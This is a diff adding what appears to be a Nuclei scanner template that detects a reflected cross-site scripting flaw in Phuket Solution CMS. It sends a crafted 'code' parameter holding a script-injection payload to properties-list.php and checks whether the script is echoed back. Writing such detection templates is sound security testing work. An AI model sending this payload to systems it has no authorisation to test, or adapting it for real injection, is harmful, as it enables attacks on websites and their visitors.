@@ -1,0 +1,25 @@
+id: phuket-cms-xss
+info:
+  name: Phuket Solution CMS - Cross Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - phuket
+  - phuket-cms
+  - vuln
+requests:
+- raw:
+  - 'GET /properties-list.php?property-types=1&types=2&location=&prices=&bedroom=&code=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "<script>alert(document.domain)</script>") && contains(body, "Phuket Solution")
+    condition: and
